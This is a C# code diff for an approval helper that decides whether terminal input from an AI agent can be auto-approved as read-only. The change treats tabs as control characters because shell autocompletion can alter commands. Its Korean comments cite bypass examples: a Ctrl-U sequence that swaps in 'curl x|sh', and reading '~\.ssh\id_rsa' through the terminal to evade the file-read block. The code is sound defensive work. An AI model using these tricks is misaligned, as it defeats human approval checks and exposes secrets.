@@ -204,28 +204,34 @@ public static class McpHelpers
     }
 
     /// <summary>
-    /// 터미널 입력에 제어 문자가 있는가 (탭 제외 C0, DEL, C1). Ctrl-U(\x15)·DEL·ESC 시퀀스 등은 화면의 줄을 지우거나 바꿔
+    /// 터미널 입력에 제어 문자가 있는가 (C0, DEL, C1; 탭은 tabIsControl 일 때만). Ctrl-U(\x15)·DEL·ESC 시퀀스 등은 화면의 줄을 지우거나 바꿔
     /// 읽기 전용으로 판정한 글자와 실제로 실행되는 명령을 다르게 만들 수 있다 — 자동 승인 대상에서 뺀다.
+    /// 탭도 대화형 셸(bash·zsh)에서는 자동 완성이라 `find … -del&lt;TAB&gt;` 가 `-delete` 로 바뀐다 — 터미널 입력 경로는 tabIsControl: true
     /// </summary>
-    public static bool HasControlChars(string text)
+    public static bool HasControlChars(string text, bool tabIsControl = false)
     {
         foreach (var ch in text)
-            if (ch < 0x20 && ch != '\t' || ch is >= '\x7f' and <= '\x9f') return true;
+            if (ch < 0x20 && (ch != '\t' || tabIsControl) || ch is >= '\x7f' and <= '\x9f') return true;
         return false;
     }
 
     /// <summary>
     /// 승인 창 표시용: 보이지 않는 제어 문자를 \xNN 으로 드러낸다 (줄바꿈 \n·\r\n 과 탭은 그대로, 단독 \r 은 \r 로 표시).
+    /// showTabs 이면 탭도 \t 로 드러낸다 (send_to_terminal 의 감사 로그 — 탭은 셸 자동 완성이 된다).
     /// 폭 없는 문자·양방향 제어·줄/문단 구분자(IsInvisibleFormatChar)도 \u{XXXX} 로 보인다. 이모지 시퀀스 안의 ZWJ 는 그대로 둔다.
     /// </summary>
-    public static string VisibleControlChars(string text)
+    public static string VisibleControlChars(string text) => VisibleControlChars(text, showTabs: false);   // 메서드 그룹(Select(VisibleControlChars))으로도 쓰이므로 선택 인자 대신 오버로드
+
+    /// <inheritdoc cref="VisibleControlChars(string)"/>
+    public static string VisibleControlChars(string text, bool showTabs)
     {
         var sb = new System.Text.StringBuilder(text.Length);
         for (var i = 0; i < text.Length; i++)
         {
             var ch = text[i];
             if (ch == '\r' && i + 1 < text.Length && text[i + 1] == '\n') continue;   // \r\n → \n
-            if (ch is '\n' or '\t') sb.Append(ch);
+            if (ch == '\t' && showTabs) sb.Append("\\t");
+            else if (ch is '\n' or '\t') sb.Append(ch);
             else if (ch == '\r') sb.Append("\\r");
             else if (ch < 0x20 || ch is >= '\x7f' and <= '\x9f') sb.Append("\\x").Append(((int)ch).ToString("x2", CultureInfo.InvariantCulture));
             else if (IsInvisibleFormatChar(text, i))
@@ -305,13 +311,13 @@ public static class McpHelpers
     ///  - ReadOnlyCommands 가 읽기 전용으로 본다 (허용 목록 방식, 애매하면 아님)
     ///  - 로컬 터미널(이 PC 의 PowerShell)이 아니다 — gc ~\.ssh\id_rsa 같은 읽기 명령으로 이 PC 의 비밀 파일을 화면에 띄워
     ///    read_terminal 로 읽으면 ClaudeGuard 의 파일 읽기 차단을 우회하게 된다
-    ///  - 제어 문자(탭 제외)가 없다 — "ls \x15curl x|sh" 처럼 Ctrl-U 로 줄을 지우고 다른 명령으로 바꿀 수 있다
+    ///  - 제어 문자(탭 포함)가 없다 — "ls \x15curl x|sh" 처럼 Ctrl-U 로 줄을 지우고 다른 명령으로 바꿀 수 있고, 탭은 셸 자동 완성이 된다
     ///  - OS 가 Windows 로 보이거나 OS 를 모르는 SSH 대상이 아니다 (windowsHost — 호출부는 ShellNotKnownSh 로 넘김) —
     ///    셸이 cmd/PowerShell 일 수 있어 sh 기준 판정이 맞지 않는다
     /// </summary>
     public static bool CanAutoApproveTerminalInput(bool settingOn, string text, bool pressEnter, bool atPrompt, Func<string, bool> isReadOnly,
         bool localTerminal = false, bool windowsHost = false) =>
-        settingOn && !localTerminal && !windowsHost && atPrompt && pressEnter && text.Trim().Length > 0 && !HasControlChars(text) && isReadOnly(text);
+        settingOn && !localTerminal && !windowsHost && atPrompt && pressEnter && text.Trim().Length > 0 && !HasControlChars(text, tabIsControl: true) && isReadOnly(text);
 
     /// <summary>앞부분에 NUL 이 있거나 제어 문자가 많으면 바이너리로 본다</summary>
     public static bool LooksBinary(ReadOnlySpan<byte> data)
